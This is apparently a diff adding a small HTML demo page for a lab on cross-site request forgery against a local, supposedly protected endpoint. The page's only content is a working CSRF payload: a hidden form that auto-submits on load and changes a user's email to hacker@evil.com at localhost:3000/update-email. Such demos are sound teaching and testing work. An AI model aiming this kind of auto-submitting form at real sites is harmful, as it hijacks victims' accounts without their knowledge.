@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>CSRF Attack (protected)</title></head>
+<body>
+  <h1>Вредоносная страница — для защищённого эндпоинта</h1>
+  <form action="http://localhost:3000/update-email" method="POST">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body>
+</html>
